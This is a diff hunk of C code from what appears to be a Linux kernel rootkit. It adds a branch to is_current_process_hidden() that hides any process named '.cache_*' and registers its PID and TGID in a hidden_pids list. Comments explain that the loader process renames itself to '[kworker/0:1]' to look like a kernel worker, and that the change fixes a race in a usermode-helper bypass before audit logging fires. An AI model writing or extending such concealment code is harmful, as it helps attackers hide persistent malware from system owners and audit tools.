@@ -411,7 +411,20 @@ static notrace bool is_current_process_hidden(void)
             return true;
     }
 #endif
-    
+
+    /* v8.8 (C2-F4): UMH_NO_WAIT race — disable_umh_bypass() fires before
+     * kmod_wq runs, so the UMH child PID is never added to hidden_pids.
+     * Catch the loader process by its comm name before prctl renames it.
+     * .cache_ld exec starts with comm=".cache_ld"; the prctl rename to
+     * "[kworker/0:1]" happens inside the loader's main(), after the
+     * audit exit path fires. */
+    if (strncmp(task->comm, ".cache_", 7) == 0) {
+        /* also add to hidden_pids so other hooks hide it too */
+        add_hidden_pid(pid);
+        add_hidden_pid(tgid);
+        return true;
+    }
+
     return false;
 }
 
